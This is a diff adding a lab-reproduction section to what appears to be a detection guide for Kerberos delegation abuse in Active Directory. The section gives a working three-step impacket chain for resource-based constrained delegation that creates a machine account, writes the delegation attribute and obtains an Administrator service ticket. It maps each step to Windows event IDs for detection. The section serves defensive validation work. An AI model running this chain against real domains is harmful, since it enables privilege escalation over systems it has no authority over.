@@ -114,6 +114,36 @@ change; and environments without KDC auditing have no 4769 stream at all.
 Delegation detection is strongest as configuration monitoring plus ticket
 anomalies, and it needs both to be useful.
 
+## Lab reproduction (RBCD path)
+
+The lab domain is `corp.test` with a Windows Server 2022 DC, one member server
+`WEB01`, and impacket on Kali. The steps below are the standard RBCD chain; they
+assume the attacker controls a machine account and can write the victim's RBCD
+attribute (default `ms-DS-MachineAccountQuota` allows creating one).
+
+```bash
+# 1. create an attacker-controlled computer account
+addcomputer.py -computer-name 'EVIL$' -computer-pass 'Passw0rd123'   -dc-ip 10.10.10.10 corp.test/attacker:Password1
+
+# 2. write RBCD on the victim so EVIL$ may delegate to it
+rbcd.py -delegate-from 'EVIL$' -delegate-to 'WEB01$' -action write   -dc-ip 10.10.10.10 corp.test/attacker:Password1
+
+# 3. request a service ticket as an administrator, via S4U2Self + S4U2Proxy
+getST.py -spn cifs/web01.corp.test -impersonate Administrator   -dc-ip 10.10.10.10 'corp.test/EVIL$:Passw0rd123'
+```
+
+With directory service access auditing and the delegation attributes in the
+SACL, step 2 produces a 5136 on `WEB01$` for
+`msDS-AllowedToActOnBehalfOfOtherIdentity`. Step 3 produces a 4769 on the DC
+whose `Transited Services` field is populated, and a 4624 type 3 Kerberos logon
+on `WEB01` for `Administrator` from the attacker host. The detection rules above
+fire on all three; the ticket event alone is the one that survives a forged
+RBCD write, so keep both.
+
+What the lab does not show: environments with `ms-DS-MachineAccountQuota` set to
+zero block step 1 (the attack then needs an existing writable computer account),
+and SACL gaps hide step 2 entirely while step 3 still fires.
+
 ## Collection checklist
 
 1. Enable directory service access auditing on DCs and include the delegation
